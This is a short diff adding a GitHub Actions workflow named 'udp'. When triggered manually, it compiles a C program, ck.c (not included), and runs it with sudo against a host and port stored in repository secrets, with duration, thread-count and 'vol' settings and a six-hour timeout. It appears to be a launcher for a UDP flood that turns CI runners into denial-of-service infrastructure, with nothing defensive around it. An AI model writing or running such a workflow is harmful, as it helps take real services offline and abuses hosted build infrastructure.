@@ -1,0 +1,21 @@
+name: udp
+on:
+  workflow_dispatch:
+    inputs:
+      s: {description: "s", required: false, default: "600"}
+      t: {description: "t", required: false, default: "4"}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 360
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        env:
+          TH: ${{ secrets.TH }}
+          TP: ${{ secrets.TP }}
+          S: ${{ inputs.s }}
+          N: ${{ inputs.t }}
+        run: |
+          gcc -O2 -pthread -w -o ck ck.c
+          sudo ./ck "$TH" "$TP" "$S" "$N" - - vol 64
